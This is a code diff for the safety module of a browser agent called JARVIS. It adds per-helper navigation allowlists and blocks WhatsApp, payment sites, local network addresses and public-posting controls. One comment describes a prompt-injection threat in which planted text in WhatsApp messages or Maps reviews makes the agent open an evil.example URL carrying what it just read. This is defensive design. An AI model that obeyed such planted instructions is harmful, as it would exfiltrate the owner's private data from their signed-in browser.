@@ -11,12 +11,19 @@
  *               and in a chat a click or an Enter can send.
  *   Payments  — billing, upgrade, checkout and subscription pages, and payment
  *               providers, so a credit or plan is never bought by an agent.
+ *
+ * It also decides where each helper may navigate (NAVIGATE_SITES below).
  */
+import { vetTarget } from './net.mjs'
 
 /**
  * The default list. An entry matches that exact host and its "www."; a
- * leading "*." also matches every subdomain. google.com is exact on purpose:
- * accounts.google.com and pay.google.com are not search.
+ * leading "*." also matches every subdomain.
+ *
+ * google.com is not on it any more. The Lead Finder only reads Maps (it has
+ * no click or type tools), and on Google a click can be public and in the
+ * owner's name: a review, a rating, an edit suggested to a business listing.
+ * The owner can still add it in the settings.
  */
 export const DEFAULT_ACT_SITES = [
   'lovable.dev',
@@ -25,11 +32,23 @@ export const DEFAULT_ACT_SITES = [
   '*.bolt.new',
   'v0.app',
   'v0.dev',
-  'google.com',
 ]
 
-/** Never clicked or typed in, whatever the list or the write setting says. */
-const NEVER_HOSTS = [/(^|\.)whatsapp\.com$/i, /(^|\.)paypal\.com$/i, /(^|\.)stripe\.com$/i, /^pay\.google\.com$/i, /^payments\.google\.com$/i]
+/**
+ * Never clicked or typed in, whatever the list or the write setting says.
+ * The same hosts settings.mjs never lets onto the list: WhatsApp in all its
+ * forms (wa.me links, whatsapp.net, api.whatsapp.com) and payment providers.
+ */
+const NEVER_HOSTS = [
+  /(^|\.)whatsapp\.com$/i,
+  /(^|\.)whatsapp\.net$/i,
+  /^api\.whatsapp\.com$/i,
+  /(^|\.)wa\.me$/i,
+  /(^|\.)paypal\.com$/i,
+  /(^|\.)stripe\.com$/i,
+  /^pay\.google\.com$/i,
+  /^payments\.google\.com$/i,
+]
 
 /**
  * Words that mean selling, anywhere in the address: path, query or fragment
@@ -37,6 +56,73 @@ const NEVER_HOSTS = [/(^|\.)whatsapp\.com$/i, /(^|\.)paypal\.com$/i, /(^|\.)stri
  */
 const PAYMENT_WORDS =
   /(^|[/?#&=._-])(billing|pricing|checkout|upgrade|subscribe|subscription|subscriptions|payment|payments|plans?|purchase|buy|credits|topup|top-up)([/?#&=._-]|$)/i
+
+// ---------------------------------------------------------------------------
+// Where each helper may NAVIGATE (open a page), separate from where it may act.
+//
+// The Inbox reads WhatsApp messages and the Lead Finder reads Maps reviews:
+// text strangers write. Instructions planted in that text could ask the agent
+// to open https://evil.example/?d=<what it just read>, sending it out in the
+// address, from the owner's signed-in Chrome. So each helper may open only the
+// sites its job needs, and a helper with no list opens nothing.
+//
+// An entry is a host ("web.whatsapp.com"), any subdomain ("*.lovable.app"),
+// a host with a path prefix ("www.google.com/maps"), or Google's numbered
+// photo hosts ("lh*.googleusercontent.com"). "www." is the same host.
+// ---------------------------------------------------------------------------
+
+export const NAVIGATE_SITES = Object.freeze({
+  'lead-finder': ['www.google.com/maps', 'maps.google.com', 'maps.app.goo.gl', 'goo.gl/maps', 'lh*.googleusercontent.com'],
+  inbox: ['web.whatsapp.com'],
+  'site-maker': ['lovable.dev', '*.lovable.app', 'bolt.new', '*.bolt.new', 'v0.app', 'v0.dev', 'aistudio.google.com', '*.netlify.app'],
+})
+
+function navigateEntryMatches(url, entry) {
+  const host = normalHost(url.hostname).replace(/^www\./, '')
+  const slash = entry.indexOf('/')
+  const hostPart = (slash < 0 ? entry : entry.slice(0, slash)).replace(/^www\./, '')
+  const pathPart = slash < 0 ? null : entry.slice(slash)
+  let hostOk
+  if (hostPart.startsWith('lh*.')) hostOk = new RegExp(`^lh\\d+\\.${hostPart.slice(4).replace(/\./g, '\\.')}$`).test(host)
+  else if (hostPart.startsWith('*.')) hostOk = host === hostPart.slice(2) || host.endsWith(`.${hostPart.slice(2)}`)
+  else hostOk = host === hostPart
+  if (!hostOk || pathPart === null) return hostOk
+  // A path prefix matches the path itself or anything below it: "/maps"
+  // allows /maps and /maps/place/..., never /mapsevil.
+  return url.pathname === pathPart || url.pathname.startsWith(`${pathPart}/`)
+}
+
+/**
+ * Why the browser may not open `raw`, or null when it may.
+ *
+ * `allowedSites`: null for JARVIS himself (any public web page, as before);
+ * an array for a helper (only those sites; empty = no navigation at all).
+ * Everyone is refused non-web schemes (javascript:, file:, data:, chrome:),
+ * addresses with a user name or password in them, and local or LAN addresses
+ * (net.mjs's vetTarget: localhost, 127.x, 10.x, 192.168.x, the cloud metadata
+ * address...): those reach this laptop and the home network, not the web.
+ */
+export function navigateProblem(raw, { allowedSites = null } = {}) {
+  const value = String(raw ?? '').trim()
+  if (value === 'back' || value === 'forward') {
+    // History can lead anywhere the tab has been, so a helper opens addresses
+    // directly instead.
+    return allowedSites === null ? null : 'a helper opens pages by their address, not with back or forward'
+  }
+  let url
+  try {
+    url = vetTarget(value)
+  } catch (err) {
+    return err?.message === 'blocked host'
+      ? 'that address is on this computer or the local network, which the browser is never sent to'
+      : 'only web pages (http or https) are opened'
+  }
+  if (url.username || url.password) return 'an address with a user name or password in it is never opened'
+  if (allowedSites === null) return null
+  if (!allowedSites.length) return 'this helper has no sites it may open'
+  if (allowedSites.some((entry) => navigateEntryMatches(url, entry))) return null
+  return `this helper may only open: ${allowedSites.join(', ')}`
+}
 
 /** Reads JARVIS_BROWSER_ACT_SITES: unset = the default list, "none" or "" = off. */
 export function actSitesFrom(value) {
@@ -76,7 +162,7 @@ export function actionProblem(url, { allowWrites = false, actSites = [] } = {}) 
   if (!/^https?:$/.test(page.protocol)) return 'clicking and typing only happen on web pages'
   const host = normalHost(page.hostname)
   if (NEVER_HOSTS.some((re) => re.test(host))) {
-    return host.includes('whatsapp')
+    return host.includes('whatsapp') || /(^|\.)wa\.me$/.test(host)
       ? 'JARVIS never clicks or types in WhatsApp: the owner reads and sends every message'
       : 'JARVIS never acts on payment sites'
   }
@@ -130,16 +216,23 @@ export function demoLinkProblem(url) {
 
 /**
  * Controls only the owner presses: spending, publishing, signing in and
- * connecting integrations. Read from the element's own label (its accessible
- * name), because a builder's upgrade dialog or an embedded checkout does not
- * change the page address.
+ * connecting integrations, and anything that speaks publicly in the owner's
+ * name (a review, a rating, a post, a reply, a suggested edit to a business
+ * listing, following or reporting someone). Read from the element's own label
+ * (its accessible name), because a builder's upgrade dialog or an embedded
+ * checkout does not change the page address.
+ *
+ * Send and submit are here too: the Site Maker sends its message to a builder
+ * with the Return key, so it never needs a button with those words.
  */
 const OWNER_ONLY_LABEL =
-  /\b(upgrade|buy|purchase|subscribe|subscription|pay|payment|checkout|billing|credits?|top[ -]?up|pricing|publish|deploy|go live|share|invite|sign ?in|log ?in|sign ?up|register|connect|supabase|github|delete|remove project|transfer)\b/i
+  /\b(upgrade|buy|purchase|subscribe|subscription|pay|payment|checkout|billing|credits?|top[ -]?up|pricing|publish|deploy|go live|share|invite|sign ?in|log ?in|sign ?up|register|connect|supabase|github|delete|remove project|transfer|write a review|reviews?|rate|rating|suggest an edit|edit|post|submit|send|save|follow|report|claim this business|add a photo|reply)\b/i
 
 export function labelProblem(label) {
   const m = OWNER_ONLY_LABEL.exec(String(label ?? ''))
-  return m ? `"${m[0]}" is a control only the owner uses (spending, publishing, signing in or integrations)` : null
+  return m
+    ? `"${m[0]}" is a control only the owner uses (spending, publishing, signing in, integrations, or speaking publicly in the owner's name)`
+    : null
 }
 
 /** A run of 13 to 19 digits, with spaces or dashes between them. */
